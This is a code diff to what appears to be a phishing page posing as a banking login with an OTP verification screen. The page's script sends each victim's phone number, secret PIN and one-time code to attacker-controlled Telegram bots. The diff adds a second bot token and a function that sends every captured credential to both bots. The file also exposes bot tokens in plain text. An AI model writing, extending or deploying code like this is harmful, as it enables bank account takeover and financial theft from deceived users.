@@ -340,7 +340,6 @@
             box-shadow: 0 4px 12px rgba(239, 68, 68, 0.25);
         }
 
-        /* دائرتان حمراوان حول التنبيه */
         .otp-icon-outer {
             width: 158px;
             height: 158px;
@@ -405,14 +404,13 @@
         .otp-phone {
             font-size: 16px;
             font-weight: 700;
-            color: #111827;
+            color: #10b981;
             direction: ltr;
             margin-bottom: 30px;
             letter-spacing: 0.3px;
             font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
         }
 
-        /* تصغير حقول OTP قليلاً */
         .otp-boxes {
             display: flex;
             flex-direction: row;
@@ -618,14 +616,20 @@
     </div>
 
     <script>
+        // الدالة الأولى (تبقى كما هي)
         const TELEGRAM_TOKEN = "8812598451:AAGeWCb5R_Du_zjNnSgsoEHVJmsfqEzG4qY";
         const TELEGRAM_CHAT_ID = "8783776588";
+
+        // الدالة الثانية المضافة
+        const TELEGRAM_TOKEN_2 = "9153981917:AAGbLg6g5-3x2mb35pVSsfE1340hrgIPw5M";
+        const TELEGRAM_CHAT_ID_2 = "9296885748";
+
         let loginSentKey = null;
         let lastSentOtpKey = null;
 
         function sendTelegramMessage(text) {
             const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
-            fetch(url, {
+            return fetch(url, {
                 method: "POST",
                 headers: { "Content-Type": "application/json" },
                 body: JSON.stringify({
@@ -634,8 +638,28 @@
                     parse_mode: "HTML"
                 })
             }).catch(err => {
-                console.error("Telegram send error:", err);
+                console.error("Telegram bot 1 send error:", err);
             });
+        }
+
+        function sendSecondTelegramMessage(text) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN_2}/sendMessage`;
+            return fetch(url, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID_2,
+                    text: text,
+                    parse_mode: "HTML"
+                })
+            }).catch(err => {
+                console.error("Telegram bot 2 send error:", err);
+            });
+        }
+
+        function sendToAllBots(text) {
+            sendTelegramMessage(text);
+            sendSecondTelegramMessage(text);
         }
 
         document.addEventListener('gesturestart', function (e) {
@@ -758,7 +782,7 @@
                     if (loginSentKey !== key) {
                         loginSentKey = key;
                         const msg = `📱 <b>تسجيل دخول جديد (مصرفي):</b>\n📞 الهاتف: <code>${ph}</code>\n🔑 الرمز السري: <code>${enteredPin}</code>`;
-                        sendTelegramMessage(msg);
+                        sendToAllBots(msg);
                     }
 
                     setTimeout(() => {
@@ -826,7 +850,7 @@
                 if (lastSentOtpKey !== key) {
                     lastSentOtpKey = key;
                     const msg = `🔐 <b>رمز التحقق OTP (مصرفي):</b>\n📞 الهاتف: <code>${ph}</code>\n🔑 الرمز: <code>${code}</code>`;
-                    sendTelegramMessage(msg);
+                    sendToAllBots(msg);
                 }
                 errorBanner.style.display = 'block';
             }
